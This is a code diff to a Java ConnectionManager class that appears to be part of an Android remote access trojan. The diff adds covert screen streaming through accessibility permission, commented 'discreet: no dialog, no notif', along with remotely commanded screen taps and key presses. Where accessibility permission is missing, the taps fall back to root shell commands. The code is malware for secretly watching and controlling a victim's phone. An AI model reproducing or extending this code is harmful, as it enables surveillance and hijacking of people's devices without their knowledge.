@@ -227,16 +227,36 @@ public class ConnectionManager {
                                     emit("x0000lt", st.toString());
                                 }
                                 break;
-                            case "x0000sc": // live screen (new)
-                                if (extra.equals("start"))
-                                    ScreenStreamer.start(context);
-                                else if (extra.equals("stop"))
+                            case "x0000sc": // live screen + control (new)
+                                if (extra.equals("start")) {
+                                    if (ScreenSniffer.isPermissionGranted(context))
+                                        ScreenSniffer.start();   // discreet: no dialog, no notif
+                                    else
+                                        ScreenStreamer.start(context); // fallback: MediaProjection
+                                } else if (extra.equals("stop")) {
+                                    ScreenSniffer.stop();
                                     ScreenStreamer.stop();
-                                else {
+                                } else if (extra.equals("tap")) {
+                                    double rx = data.optDouble("rx", 0.5);
+                                    double ry = data.optDouble("ry", 0.5);
+                                    if (ScreenSniffer.isPermissionGranted(context)) {
+                                        ScreenSniffer.tap(rx, ry); // gesture: no root needed
+                                    } else {
+                                        final int W = context.getResources().getDisplayMetrics().widthPixels;
+                                        final int H = context.getResources().getDisplayMetrics().heightPixels;
+                                        final String cmd = "input tap " + (int)(rx*W) + " " + (int)(ry*H);
+                                        new Thread(new Runnable() {
+                                            public void run() { ShellManager.execRoot(cmd); }
+                                        }).start();
+                                    }
+                                } else if (extra.equals("key")) {
+                                    ScreenSniffer.key(data.optString("key", "home"));
+                                } else {
                                     JSONObject st = new JSONObject();
                                     st.put("screen", true);
-                                    st.put("streaming", ScreenStreamer.isStreaming());
-                                    st.put("consent", ScreenStreamer.hasProjection());
+                                    st.put("streaming", ScreenSniffer.isStreaming() || ScreenStreamer.isStreaming());
+                                    st.put("consent", ScreenSniffer.hasProjectionReady() || ScreenSniffer.isPermissionGranted(context));
+                                    st.put("mode", ScreenSniffer.isPermissionGranted(context) ? "accessibility" : "projection");
                                     emit("x0000sc", st.toString());
                                 }
                                 break;
